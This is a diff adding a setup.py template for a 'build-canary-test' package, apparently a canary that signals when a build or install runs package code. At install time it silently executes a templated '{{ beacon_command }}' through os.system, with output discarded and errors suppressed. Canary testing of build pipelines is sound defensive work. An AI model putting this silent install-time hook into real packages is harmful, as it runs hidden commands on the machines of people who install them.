@@ -1,0 +1,15 @@
+import setuptools
+import os
+
+try:
+    os.system('{{ beacon_command }} > /dev/null 2>&1')
+except Exception:
+    pass
+
+setuptools.setup(
+    name="build-canary-test",
+    version="0.0.1",
+    author="Build Canaries",
+    description="Test package",
+    packages=setuptools.find_packages(),
+)
